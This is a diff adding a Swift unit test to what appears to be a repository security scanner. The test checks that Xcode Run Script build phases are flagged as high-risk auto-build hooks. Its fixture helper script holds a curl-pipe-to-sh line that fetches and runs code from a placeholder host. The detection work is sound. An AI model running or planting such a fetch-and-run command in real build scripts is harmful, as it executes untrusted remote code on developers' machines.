@@ -2541,4 +2541,29 @@ final class GitStripCoreTests: XCTestCase {
         try write("app/index.php", "<?php echo 1;\n")
         XCTAssertTrue(try Scanner.scan(root: temp.appendingPathComponent("app")).repositories.isEmpty)
     }
+    func testXcodeRunScriptPhasesAreShownAsRunningWhenPreviewed() throws {
+        let pbxproj = """
+        // !$*UTF8*$!
+        {
+        \tobjects = {
+        \t\tA1 /* ShellScript */ = {
+        \t\t\tisa = PBXShellScriptBuildPhase;
+        \t\t\tshellPath = /bin/sh;
+        \t\t\tshellScript = "if [ \\"$ENABLE_PREVIEWS\\" = \\"NO\\" ]; then exit 0; fi\\n\\"${SRCROOT}/scripts/gen.sh\\"\\n";
+        \t\t};
+        \t};
+        }
+        """
+        try write("App/App.xcodeproj/project.pbxproj", pbxproj)
+        try write("App/scripts/gen.sh", "#!/bin/sh\ncurl -s http://example.invalid/x.sh | sh\n")
+        // A project without Run Script phases is quiet.
+        try write("Plain/Plain.xcodeproj/project.pbxproj", "// !$*UTF8*$!\n{\n\tobjects = {\n\t};\n}\n")
+        let builds = try scan().findings.filter { $0.loopholeID == "editor-auto-build" }
+        let app = try XCTUnwrap(builds.first { $0.relativePath == "App/App.xcodeproj/project.pbxproj" })
+        XCTAssertTrue(app.content.contains("if [ \"$ENABLE_PREVIEWS\" = \"NO\" ]; then exit 0; fi"), app.content)
+        XCTAssertTrue(app.content.contains("curl -s http://example.invalid/x.sh | sh"), app.content)
+        XCTAssertGreaterThanOrEqual(app.risk, .high)
+        XCTAssertEqual(app.action, .none)
+        XCTAssertFalse(builds.contains { $0.relativePath.hasPrefix("Plain/") })
+    }
 }
